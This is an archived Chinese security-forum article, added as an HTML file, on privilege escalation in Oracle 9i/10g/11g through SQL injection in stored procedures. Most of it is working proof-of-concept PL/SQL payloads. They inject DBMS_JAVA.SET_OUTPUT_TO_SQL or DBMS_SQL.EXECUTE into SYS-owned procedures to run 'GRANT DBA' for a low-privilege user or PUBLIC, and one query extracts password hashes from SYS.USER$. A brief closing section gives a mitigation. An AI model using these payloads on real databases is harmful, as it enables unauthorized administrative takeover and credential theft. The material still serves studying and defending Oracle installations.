@@ -1,0 +1,250 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>渗透Oracle 11g（续）</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>渗透Oracle 11g（续）</h1>
+
+<div class="meta">
+
+作者：winxwin
+
+<br>
+
+发布时间：2013-07-20 12:49:39
+
+<br>
+
+浏览：13058
+
+&nbsp;&nbsp;
+
+评论：12
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">渗透Oracle 11g（续）</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-07-20 12:49:39</span>
+<span class="meta_comments"><a href="articles-23609.html#comments">12</a></span>
+                        <span class="meta_author"><a href="members-profile-5944.html" title="winxwin" rel="author" class="article-meta-data"><i class="fa fa-user"></i>winxwin</a></span>
+                        <span class="meta_eyes">13058</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">刚发的文章竟然自己没权限访问了，麻烦版主给我升个级<img src="images/smilies/default2/xiudou (24).gif" smilieid="483" border="0" alt=""> <br>
+<br>
+接上回，继续分析。<br>
+<br>
+一.&nbsp;&nbsp;漏洞概要<br>
+漏洞描述： <br>
+Oralce内部的一些存储过程或是函数存在SQL注入漏洞，利用这些漏洞我们可以将我们要执行的SQL语句或是危险函数注入到存储过程当中执行。<br>
+受影响版本：<br>
+Oracle 9i/10gR1/10gR2/11gR1<br>
+二.&nbsp;&nbsp;原理分析<br>
+Oralce内部的一些存储过程或是函数存在SQL注入漏洞，利用这些漏洞我们可以将我们要执行的SQL语句或是危险函数注入到存储过程当中执行。<br>
+首先说一下存储过程注入的原理。下面我们自定义一个存在注入漏洞的存储过程，代码如下：<br>
+CREATE OR REPLACE PROCEDURE VULNPROC(P_OWNER VARCHAR2) AS<br>
+TYPE C_TYPE IS REF CURSOR;<br>
+CV C_TYPE;<br>
+BUFFER VARCHAR2(20000);<br>
+BEGIN<br>
+&nbsp; &nbsp; DBMS_OUTPUT.ENABLE(1000000);<br>
+&nbsp; &nbsp; OPEN CV FOR 'SELECT OBJECT_NAME FROM ALL_OBJECTS WHERE OWNER = ''' || P_OWNER || ''' AND OBJECT_TYPE=''LIBRARY''';<br>
+&nbsp; &nbsp; LOOP<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;FETCH CV INTO buffer;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;DBMS_OUTPUT.PUT_LINE(BUFFER);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;EXIT WHEN CV%NOTFOUND;<br>
+&nbsp; &nbsp; END LOOP;<br>
+&nbsp; &nbsp; CLOSE CV;<br>
+END;<br>
+/<br>
+SET SERVEROUTPUT ON<br>
+EXEC SYS.VULNPROC('SYS');<br>
+很明显这个是单纯的字符串拼接，参数P_OWNER是我们能够控制的，这里执行的SQL语句是：<br>
+<br>
+SELECT OBJECT_NAME FROM ALL_OBJECTS WHERE OWNER = 'SYS' AND OBJECT_TYPE='LIBRARY';<br>
+<br>
+但是如果我们执行的是如下代码：<br>
+<br>
+EXEC SYS.VULNPROC('SYS'' UNION SELECT PASSWORD FROM SYS.USER$--');<br>
+<br>
+依然执行成功，但实际执行的SQL：<br>
+<br>
+SELECT OBJECT_NAME FROM ALL_OBJECTS WHERE OWNER = 'SYS' UNION SELECT PASSWORD FROM SYS.USER$--' AND OBJECT_TYPE='LIBRARY';<br>
+<br>
+<br>
+OK，下面转入正题。在Oracle 11g当中，我们可以利用DBMS_JAVA作为辅助注入的函数。在oracle10g时代，我们可以利用DBMS_SQL.EXECUTE辅助注入执行我们的SQL语句，但到了Oracle 11g由于安全机制的完善，不能再用dbms_sql.execute函数辅助注入，取而代之的是DBMS_JAVA.SET_OUTPUT_TO_SQL函数。首先来看一下DBMS_JAVA.SET_OUTPUT_TO_SQL的描述：<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/1307201246457bb26226c9f377.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/1307201246457bb26226c9f377.jpg" class="size-full visible animated" width="480px"></a></div><br>
+这里参数STMT可以注入我们的SQL语句。<br>
+假如存在一个属主为SYS并且PUBLIC用户也有权限执行的存储过程VULNPROC，我们便可以利用注入将DBMS_JAVA.SET_OUTPUT_TO_SQL函数注入到VULNPROC中去，但这并不以意味着SET_OUTPUT_TO_SQL就会执行，我们还要想办法构造java输出来触发DBMS_JAVA.SET_OUTPUT_TO_SQL执行，通过反复查找发现在oracle/aurora/util中的Test.class中有system.out，代码如下所示：<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/130720124604d8b85a58ccf1bb.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/130720124604d8b85a58ccf1bb.jpg" class="size-full visible animated" width="480px"></a></div><br>
+这样通过调用DBMS_JAVA.RUNJAVA执行Test.class文件（前文中提到利用DBMS_JVM_EXP_PERMS获取java执行权限），触发SET_OUTPUT_TO_SQL执行，进而以SYS权限执行我们插入的SQL命令。代码如下：<br>
+EXEC SYS.VULNPROC('FOO''||DBMS_JAVA.SET_OUTPUT_TO_SQL(''ID'',''DECLARE PRAGMA AUTONOMOUS_TRANSACTION; BEGIN EXECUTE IMMEDIATE ''''GRANT DBA TO PUBLIC''''; DBMS_OUTPUT.PUT_LINE(:1); END;'',''TEXT'')||''BAR');<br>
+<br>
+SELECT DBMS_JAVA.RUNJAVA('oracle/aurora/util/Test') FROM DUAL;<br>
+<br>
+<br>
+在Oracle 10g当中也存在类似的注入漏洞，例如SYS.LT.COMPRESSWORKSPACETREE、SYS.LT.MERGEWORKSPACE、SYS.LT.REMOVEWORKSPACE这几个存储过程，利用方法大同小异：<br>
+<br>
+DECLARE<br>
+MYC NUMBER;<br>
+BEGIN<br>
+MYC := DBMS_SQL.OPEN_CURSOR;<br>
+DBMS_SQL.PARSE(MYC,'declare <br>
+pragma autonomous_transaction;begin execute immediate ''GRANT DBA TO DBSNMP'';commit;end;',0);<br>
+SYS.LT.CREATEWORKSPACE('x''||dbms_sql.execute('||MYC||')||''--');<br>
+SYS.LT.COMPRESSWORKSPACETREE('x''||dbms_sql.execute('||MYC||')||''--'); <br>
+END;<br>
+<br>
+这里首先定义一个游标MYC，然后利用存储过程的注入漏洞注入dbms_sql.execute函数执行我们的SQL。<br>
+三.&nbsp;&nbsp;技术验证<br>
+3.1&nbsp;&nbsp;11g当中的利用<br>
+因为未能找到11g下存在注入的存储过程，所以我们只能编写一个存在注入的来演示SET_OUTPUT_TO_SQL函数的利用，严格上讲这顶多算是一个意淫，不过可以留待以后真正发现oracle11g存在注入的存储过程时再利用。<br>
+下面给出PoC:<br>
+CREATE OR REPLACE PROCEDURE VULNPROC(P_OWNER VARCHAR2) AS<br>
+TYPE C_TYPE IS REF CURSOR;<br>
+CV C_TYPE;<br>
+BUFFER VARCHAR2(20000);<br>
+BEGIN<br>
+&nbsp; &nbsp; DBMS_OUTPUT.ENABLE(1000000);<br>
+&nbsp; &nbsp; OPEN CV FOR 'SELECT OBJECT_NAME FROM ALL_OBJECTS WHERE OWNER = ''' || P_OWNER || ''' AND OBJECT_TYPE=''LIBRARY''';<br>
+&nbsp; &nbsp; LOOP<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;FETCH CV INTO buffer;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;DBMS_OUTPUT.PUT_LINE(BUFFER);<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;EXIT WHEN CV%NOTFOUND;<br>
+&nbsp; &nbsp; END LOOP;<br>
+&nbsp; &nbsp; CLOSE CV;<br>
+END;<br>
+/<br>
+EXEC SYS.VULNPROC('FOO''||DBMS_JAVA.SET_OUTPUT_TO_SQL(''ID'',''DECLARE PRAGMA AUTONOMOUS_TRANSACTION; BEGIN EXECUTE IMMEDIATE ''''GRANT DBA TO GENXOR''''; DBMS_OUTPUT.PUT_LINE(:1); END;'',''TEXT'')||''BAR');<br>
+<br>
+SELECT DBMS_JAVA.RUNJAVA('oracle/aurora/util/Test') FROM DUAL;<br>
+其实以上最后两句代码可以合为一句，这个在web渗透当中很实用，代码如下：<br>
+EXEC SYS.VULNPROC('FOO''||DBMS_JAVA.RUNJAVA(''oracle/aurora/util/Test''||DBMS_JAVA.SET_OUTPUT_TO_SQL(''ID'',''DECLARE PRAGMA AUTONOMOUS_TRANSACTION; BEGIN EXECUTE IMMEDIATE ''''GRANT DBA TO GENXOR''''; DBMS_OUTPUT.PUT_LINE(:1); END;'',''TEXT''))||''BAR');<br>
+<br>
+下面是利用验证，首先以sys权限登录创建一个genxor账户，密码password，并只给CREATE SESSION权限，如图所示：<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/13072012465d88c2a3fb6dafee.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/13072012465d88c2a3fb6dafee.jpg" class="size-full visible animated" width="480px"></a></div><br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/1307201246efca71390c02c8fb.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/1307201246efca71390c02c8fb.jpg" class="size-full visible animated" width="480px"></a></div><br>
+然后以sys权限创建存储过程VULNPROC，并将其执行权限赋个PUBLIC，如图所示：<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/1307201246218c01f43f4c5e54.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/1307201246218c01f43f4c5e54.jpg" class="size-full visible animated" width="480px"></a></div><br>
+下面执行我们的PoC代码，将dba角色赋给genxor，如图<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/1307201246107bcbc3bbc43d9a.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/1307201246107bcbc3bbc43d9a.jpg" class="size-full visible animated" width="480px"></a></div><br>
+3.2&nbsp;&nbsp;9i/10g当中的利用<br>
+先给出PoC：<br>
+DECLARE<br>
+MYC NUMBER;<br>
+BEGIN<br>
+MYC := DBMS_SQL.OPEN_CURSOR;<br>
+DBMS_SQL.PARSE(MYC,'declare <br>
+pragma autonomous_transaction;begin execute immediate ''GRANT DBA TO GENXOR'';commit;end;',0);<br>
+SYS.LT.CREATEWORKSPACE('x''||dbms_sql.execute('||MYC||')||''--');<br>
+SYS.LT.REMOVEWORKSPACE('x''||dbms_sql.execute('||MYC||')||''--'); <br>
+END;<br>
+/<br>
+因为10g当中可以利用dbms_sql.execute方法，所以相对简单一些，SYS中的LT包中存在COMPRESSWORKSPACETREE、MERGEWORKSPACE、REMOVEWORKSPACE这三个存储过程，利用方法相同，但是经过测试发现利用REMOVEWORKSPACE最绿色环保无污染，因为利用COMPRESSWORKSPACETREE、MERGEWORKSPACE会遗留被创建的工作空间，并且无法直接删除，必须执行$ORACLE_HOME/rdbms/admin/owmuinst.plb脚本，卸载WORKSPACE MANAGER才能根除。利用过程如下：<br>
+ <div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1307/1307201246765c714a92fe174b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1307/1307201246765c714a92fe174b.jpg" class="size-full visible animated" width="480px"></a></div><br>
+四.&nbsp;&nbsp;总结<br>
+4.1&nbsp;&nbsp;漏洞小结<br>
+关于oracle存储过程存在注入的问题，关键在于如何将SQL语句或是危险函数注入到存储过程中去以及如何触发函数执行。<br>
+4.2&nbsp;&nbsp;防护方案<br>
+回收PUBLIC用户的DBMS_JAVA、LT、DBMS_JVM_EXP_PERMS以及DBMS_JAVA_TEST等package的执行权限。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/59/44_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5944.html"><span>winxwin</span></a><span class="posts">8篇文章</span><span class="posts">38篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
